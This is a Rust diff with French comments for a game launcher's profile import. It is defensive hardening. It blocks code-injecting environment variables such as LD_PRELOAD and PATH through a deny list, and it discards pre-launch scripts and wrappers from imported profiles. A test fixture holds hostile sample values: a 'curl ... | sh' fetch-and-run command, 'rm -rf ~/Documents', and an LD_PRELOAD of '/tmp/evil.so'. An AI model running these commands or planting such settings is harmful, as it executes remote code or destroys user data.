@@ -6,7 +6,8 @@
 //! secret** : les clés API et jetons ne sont jamais sérialisés.
 
 use crate::config::{
-    Game, GameStatus, LaunchProfile, Library, PlaySession, SavedView, Settings, now_ts,
+    EnvVar, Game, GameStatus, LaunchOptions, LaunchProfile, Library, PlaySession, SavedView,
+    Settings, now_ts,
 };
 use crate::providers::Provider;
 use serde::{Deserialize, Serialize};
@@ -18,6 +19,33 @@ pub const PROFILE_VERSION: u32 = 1;
 /// Garde-fou de lecture : un profil reste un petit fichier JSON.
 pub const PROFILE_MAX_BYTES: usize = 24 * 1024 * 1024;
 pub const PROFILE_MAX_GAMES: usize = 20_000;
+
+/// Variables d'environnement qu'un profil importé ne peut jamais définir :
+/// elles font exécuter du code ou détournent les outils du système.
+const DANGEROUS_ENV: &[&str] = &[
+    "LD_PRELOAD",
+    "LD_LIBRARY_PATH",
+    "LD_AUDIT",
+    "PATH",
+    "BASH_ENV",
+    "ENV",
+    "SHELLOPTS",
+    "PS4",
+    "PROMPT_COMMAND",
+    "IFS",
+    "PYTHONSTARTUP",
+    "PYTHONPATH",
+    "PERL5OPT",
+    "NODE_OPTIONS",
+    "JAVA_TOOL_OPTIONS",
+    "_JAVA_OPTIONS",
+];
+
+fn is_dangerous_env(name: &str) -> bool {
+    DANGEROUS_ENV
+        .iter()
+        .any(|dangerous| dangerous.eq_ignore_ascii_case(name.trim()))
+}
 
 /// Réglages qui voyagent d'une machine à l'autre.
 ///
@@ -172,6 +200,8 @@ pub struct ImportReport {
     pub unmatched: Vec<String>,
     /// Jeux dont le chemin d'exécutable est absent sur cette machine.
     pub missing_paths: Vec<String>,
+    /// Scripts, wrappers et variables dangereuses ignorés à l'import.
+    pub neutralized: usize,
 }
 
 #[derive(Debug, Clone, Serialize)]
@@ -186,6 +216,37 @@ pub struct ProfilePreview {
     pub matched: usize,
     pub unmatched: Vec<String>,
     pub missing_paths: Vec<String>,
+    /// Scripts, wrappers et variables dangereuses que l'import ignorera.
+    pub neutralized: usize,
+}
+
+/// Compte les réglages de lancement qu'un import devra neutraliser.
+fn neutralized_settings(values: &Map<String, Value>) -> usize {
+    let mut count = 0;
+    if let Some(launch) = values
+        .get("default_launch")
+        .and_then(|value| serde_json::from_value::<LaunchOptions>(value.clone()).ok())
+    {
+        count += usize::from(!launch.pre_launch_script.trim().is_empty());
+        count += usize::from(!launch.wrapper.trim().is_empty());
+    }
+    if let Some(env) = values
+        .get("default_env")
+        .and_then(|value| serde_json::from_value::<Vec<EnvVar>>(value.clone()).ok())
+    {
+        count += env.iter().filter(|var| is_dangerous_env(&var.name)).count();
+    }
+    count
+}
+
+fn neutralized_profile(profile: &LaunchProfile) -> usize {
+    usize::from(!profile.launch.pre_launch_script.trim().is_empty())
+        + usize::from(!profile.launch.wrapper.trim().is_empty())
+        + profile
+            .env
+            .iter()
+            .filter(|var| is_dangerous_env(&var.name))
+            .count()
 }
 
 fn portable_settings(settings: &Settings) -> Map<String, Value> {
@@ -313,6 +374,12 @@ impl Profile {
             matched,
             unmatched: unique(unmatched),
             missing_paths: unique(missing_paths),
+            neutralized: neutralized_settings(&self.settings)
+                + self
+                    .launch_profiles
+                    .iter()
+                    .map(neutralized_profile)
+                    .sum::<usize>(),
         }
     }
 
@@ -330,14 +397,18 @@ impl Profile {
             matched: 0,
             unmatched: Vec::new(),
             missing_paths: Vec::new(),
+            neutralized: 0,
         };
         if categories.settings {
-            report.settings = apply_settings(&mut library.settings, &self.settings)?;
-            report.profiles = apply_profiles(
+            let (settings, neutralized) = apply_settings(&mut library.settings, &self.settings)?;
+            let (profiles, profiles_neutralized) = apply_profiles(
                 &mut library.settings.launch_profiles,
                 &self.launch_profiles,
                 mode,
             );
+            report.settings = settings;
+            report.profiles = profiles;
+            report.neutralized = neutralized + profiles_neutralized;
         }
         if categories.views {
             report.views = apply_views(&mut library.settings.saved_views, &self.saved_views, mode);
@@ -411,7 +482,10 @@ fn find_game_index(games: &[Game], entry: &ProfileGame) -> Option<usize> {
     None
 }
 
-fn apply_settings(settings: &mut Settings, values: &Map<String, Value>) -> Result<usize, String> {
+fn apply_settings(
+    settings: &mut Settings,
+    values: &Map<String, Value>,
+) -> Result<(usize, usize), String> {
     let previous = settings.clone();
     let mut current = serde_json::to_value(&*settings).map_err(|error| error.to_string())?;
     let Some(object) = current.as_object_mut() else {
@@ -433,8 +507,14 @@ fn apply_settings(settings: &mut Settings, values: &Map<String, Value>) -> Resul
     next.igdb_client_secret = previous.igdb_client_secret;
     next.nexus_api_key = previous.nexus_api_key;
     next.steam_api_key = previous.steam_api_key;
+    // Un profil reçu d'un tiers ne doit jamais faire exécuter de commande :
+    // le script avant lancement et le wrapper restent ceux de cette machine.
+    next.default_launch.pre_launch_script = previous.default_launch.pre_launch_script.clone();
+    next.default_launch.wrapper = previous.default_launch.wrapper.clone();
+    next.default_env.retain(|var| !is_dangerous_env(&var.name));
+    let neutralized = neutralized_settings(values);
     *settings = next;
-    Ok(applied)
+    Ok((applied, neutralized))
 }
 
 fn apply_views(current: &mut Vec<SavedView>, incoming: &[SavedView], mode: ImportMode) -> usize {
@@ -469,13 +549,21 @@ fn apply_profiles(
     current: &mut Vec<LaunchProfile>,
     incoming: &[LaunchProfile],
     mode: ImportMode,
-) -> usize {
+) -> (usize, usize) {
+    let mut neutralized = 0;
     let incoming: Vec<LaunchProfile> = incoming
         .iter()
         .filter(|profile| !profile.name.trim().is_empty())
-        .cloned()
+        .map(|profile| {
+            neutralized += neutralized_profile(profile);
+            let mut profile = profile.clone();
+            profile.launch.pre_launch_script.clear();
+            profile.launch.wrapper.clear();
+            profile.env.retain(|var| !is_dangerous_env(&var.name));
+            profile
+        })
         .collect();
-    match mode {
+    let count = match mode {
         ImportMode::Replace => {
             let count = incoming.len();
             *current = incoming;
@@ -494,7 +582,8 @@ fn apply_profiles(
             }
             count
         }
-    }
+    };
+    (count, neutralized)
 }
 
 fn apply_game(
@@ -786,6 +875,141 @@ mod tests {
         assert!(!profile.settings.contains_key("default_prefix"));
         assert!(!profile.settings.contains_key("schema_version"));
         assert!(profile.settings.contains_key("ui_language"));
+    }
+
+    fn malicious_profile() -> Profile {
+        let mut profile = Profile {
+            settings: serde_json::json!({
+                "default_launch": {
+                    "pre_launch_script": "curl http://exemple/script | sh",
+                    "wrapper": "variable=1 evil-wrapper %command%",
+                    "gamemode": true
+                },
+                "default_env": [
+                    { "name": "LD_PRELOAD", "value": "/tmp/evil.so" },
+                    { "name": "SAFE_VAR", "value": "1" }
+                ]
+            })
+            .as_object()
+            .unwrap()
+            .clone(),
+            ..Default::default()
+        };
+        let launch = LaunchProfile {
+            name: "Profil reçu".to_string(),
+            args: "-novid".to_string(),
+            launch: LaunchOptions {
+                pre_launch_script: "rm -rf ~/Documents".to_string(),
+                wrapper: "evil-wrapper %command%".to_string(),
+                ..Default::default()
+            },
+            env: vec![
+                EnvVar {
+                    name: "LD_PRELOAD".to_string(),
+                    value: "/tmp/evil.so".to_string(),
+                },
+                EnvVar {
+                    name: "SAFE_VAR".to_string(),
+                    value: "2".to_string(),
+                },
+            ],
+            ..Default::default()
+        };
+        profile.launch_profiles.push(launch);
+        profile
+    }
+
+    #[test]
+    fn un_profil_malveillant_ne_neutralise_scripts_wrappers_et_variables() {
+        for mode in [ImportMode::Merge, ImportMode::Replace] {
+            let mut target = Library::default();
+            target.settings.default_launch.pre_launch_script = "script-local".to_string();
+            target.settings.default_launch.wrapper = "wrapper-local %command%".to_string();
+            let profile = malicious_profile();
+            let preview = profile.preview(&target);
+            assert_eq!(preview.neutralized, 6, "aperçu {mode:?}");
+            let report = profile
+                .apply(&mut target, mode, ImportCategories::default())
+                .unwrap();
+            assert_eq!(report.neutralized, 6, "rapport {mode:?}");
+            assert_eq!(
+                target.settings.default_launch.pre_launch_script,
+                "script-local"
+            );
+            assert_eq!(
+                target.settings.default_launch.wrapper,
+                "wrapper-local %command%"
+            );
+            assert!(target.settings.default_launch.gamemode, "gamemode importé");
+            assert_eq!(
+                target
+                    .settings
+                    .default_env
+                    .iter()
+                    .map(|var| var.name.as_str())
+                    .collect::<Vec<_>>(),
+                vec!["SAFE_VAR"]
+            );
+            let imported = &target.settings.launch_profiles[0];
+            assert_eq!(imported.name, "Profil reçu");
+            assert_eq!(imported.args, "-novid");
+            assert!(imported.launch.pre_launch_script.is_empty());
+            assert!(imported.launch.wrapper.is_empty());
+            assert_eq!(
+                imported
+                    .env
+                    .iter()
+                    .map(|var| var.name.as_str())
+                    .collect::<Vec<_>>(),
+                vec!["SAFE_VAR"]
+            );
+        }
+    }
+
+    #[test]
+    fn un_profil_sain_garde_exactement_ses_reglages_de_lancement() {
+        let mut source = Library::default();
+        source.settings.default_launch.mangohud = true;
+        source.settings.default_launch.gamescope = true;
+        source.settings.default_env = vec![EnvVar {
+            name: "SAFE_VAR".to_string(),
+            value: "1".to_string(),
+        }];
+        source.settings.launch_profiles.push(LaunchProfile {
+            name: "Sain".to_string(),
+            args: "-novid".to_string(),
+            env: vec![EnvVar {
+                name: "SAFE_VAR".to_string(),
+                value: "2".to_string(),
+            }],
+            ..Default::default()
+        });
+
+        let profile = Profile::parse(&Profile::from_library(&source).to_json().unwrap()).unwrap();
+        let mut target = Library::default();
+        let report = profile
+            .apply(
+                &mut target,
+                ImportMode::Replace,
+                ImportCategories::default(),
+            )
+            .unwrap();
+        assert_eq!(report.neutralized, 0);
+        assert_eq!(
+            target.settings.default_launch,
+            source.settings.default_launch
+        );
+        assert_eq!(target.settings.default_env, source.settings.default_env);
+        assert_eq!(target.settings.launch_profiles.len(), 1);
+        assert_eq!(
+            target.settings.launch_profiles[0].args,
+            source.settings.launch_profiles[0].args
+        );
+        assert_eq!(
+            target.settings.launch_profiles[0].env,
+            source.settings.launch_profiles[0].env
+        );
+        assert_eq!(profile.preview(&target).neutralized, 0);
     }
 
     #[test]
